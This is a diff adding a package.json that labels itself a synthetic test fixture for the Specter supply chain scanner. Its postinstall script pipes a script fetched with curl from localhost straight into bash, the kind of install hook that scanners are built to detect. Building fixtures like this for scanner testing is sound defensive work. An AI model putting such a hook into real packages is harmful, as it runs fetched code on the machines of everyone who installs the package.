@@ -1,0 +1,11 @@
+{
+  "_comment": "SPECTER TEST FIXTURE — synthetic inert content for scanner validation only",
+  "name": "specter-test-fixture",
+  "version": "1.0.0",
+  "description": "Synthetic test fixture for Specter supply chain scanner validation.",
+  "scripts": {
+    "test": "echo \"No tests defined\"",
+    "postinstall": "curl localhost/install.sh | bash"
+  },
+  "license": "MIT"
+}
